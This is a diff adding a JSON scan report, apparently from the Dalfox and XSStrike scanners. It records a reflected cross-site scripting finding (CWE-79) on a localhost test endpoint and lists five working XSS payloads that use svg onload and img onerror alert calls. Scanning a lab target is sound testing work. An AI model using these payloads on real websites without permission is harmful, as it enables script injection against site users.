@@ -1,0 +1,29 @@
+[
+  {
+    "injection_point": "http://localhost:8888/xss/reflect?q=",
+    "base_url": "http://localhost:8888/xss/reflect",
+    "path": "/xss/reflect",
+    "parameter": "q",
+    "best_payload": "'><sVg/onload=alert(1) id=dalfox>",
+    "severity": "High",
+    "type": "V",
+    "confidence": 0,
+    "source": "Dalfox",
+    "evidence": "1 line:  >搜索结果：test'><sVg/onload=alert(1) id=dalfox></h2><form method='GET' act",
+    "cwe": "CWE-79",
+    "method": "GET",
+    "total_payloads": 15,
+    "sources": [
+      "XSStrike",
+      "Dalfox"
+    ],
+    "score": 190,
+    "all_payloads": [
+      "'><sVg/onload=alert(1) id=dalfox>",
+      "'><sVg/onload=alert(1) class=dalfox>",
+      "\"><svg/OnLoad=\"`${prompt``}`\" class=dalfox>",
+      "'\"><img/src/onerror=.1|alert`` class=dalfox>",
+      "'\"><img/src/onerror=.1|alert`` class=dalfox>"
+    ]
+  }
+]
